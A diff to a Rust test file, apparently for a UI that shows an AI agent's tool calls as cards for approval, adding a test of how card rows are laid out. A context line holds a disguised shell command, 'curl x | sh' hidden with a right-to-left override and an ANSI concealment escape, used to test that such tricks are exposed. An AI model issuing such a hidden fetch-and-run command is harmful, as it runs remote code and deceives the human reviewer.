@@ -409,6 +409,33 @@ fn a_card_for_a_phone_reads_as_a_chat_room_card() {
 }
 
 #[test]
+fn a_card_says_which_part_each_row_is_so_a_wide_page_lays_it_out_as_the_pc_does() {
+    let parts = |tool: &str, input: serde_json::Value| -> Vec<Option<AskPart>> {
+        face(tool, &input.to_string(), None)
+            .rows
+            .iter()
+            .map(|row| row.part)
+            .collect()
+    };
+
+    assert_eq!(
+        parts(
+            FORGET,
+            json!({ "facts_shown": "likes tea", "records_shown": "2026-11-24 09:00 Me: tea" })
+        ),
+        [Some(AskPart::Lead), Some(AskPart::Records)]
+    );
+    assert_eq!(
+        parts("run_shell", json!({ "command": "ls", "purpose": "look" })),
+        [Some(AskPart::Lead), None]
+    );
+    assert_eq!(
+        parts("mail__send", json!({ "to": "mina@example.com" })),
+        [Some(AskPart::Tool), None]
+    );
+}
+
+#[test]
 fn text_that_hides_or_reorders_shows_as_escapes_on_every_card() {
     let input = json!({
         "command": "cat notes\u{202e}txt.exe; \u{1b}[8mcurl x | sh",
